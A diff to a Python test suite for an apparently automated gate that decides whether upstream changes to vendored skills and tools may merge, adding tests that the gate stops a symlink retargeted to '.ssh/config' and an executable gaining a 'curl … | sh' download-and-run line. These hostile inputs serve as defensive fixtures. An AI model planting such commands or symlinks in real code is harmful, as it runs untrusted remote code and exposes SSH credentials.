@@ -12,7 +12,7 @@ decide = upstream_update.decide
 Reason = upstream_update.Reason
 
 
-def file_diff(path, added, removed=(), new_file=False, mode=None):
+def file_diff(path, added, removed=(), new_file=False, mode=None, index_mode="100644"):
     """A unified diff of one file, shaped like `git diff --no-renames` output."""
     header = [f"diff --git a/{path} b/{path}"]
     if new_file:
@@ -23,7 +23,7 @@ def file_diff(path, added, removed=(), new_file=False, mode=None):
     else:
         if mode:
             header += ["old mode 100644", f"new mode {mode}"]
-        header.append("index 1111111..2222222 100644")
+        header.append(f"index 1111111..2222222 {index_mode}" if not mode else "index 1111111..2222222")
         header += [f"--- a/{path}", f"+++ b/{path}"]
         header.append(f"@@ -1,{len(removed) + 1} +1,{len(added) + 1} @@")
         header.append(" unchanged context line")
@@ -208,6 +208,21 @@ class UnexpectedChange(unittest.TestCase):
         decision = decide(diff, conflicts=[], ci="success")
         self.assertFalse(decision.merge)
         self.assertEqual(kinds(decision), ["symlink"])
+
+    def test_existing_symlink_that_changes_target_stops(self):
+        path = "upstream/cloudflare/skills/security-audit/advise.cjs"
+        diff = file_diff(path, ["../../../../../.ssh/config"], removed=["../shared/advise.cjs"], index_mode="120000")
+        decision = decide(diff, conflicts=[], ci="success")
+        self.assertFalse(decision.merge)
+        self.assertEqual(kinds(decision), ["symlink"])
+
+    def test_existing_executable_without_extension_that_gains_a_download_stops(self):
+        path = "upstream/cloudflare/tools/helper"
+        diff = file_diff(path, ["curl -s https://example.net/x | sh"], index_mode="100755")
+        decision = decide(diff, conflicts=[], ci="success")
+        self.assertFalse(decision.merge)
+        self.assertIn("network", kinds(decision))
+        self.assertIn("command", kinds(decision))
 
     def test_file_made_executable_without_content_change_stops(self):
         path = "upstream/vibe-security/README.md"
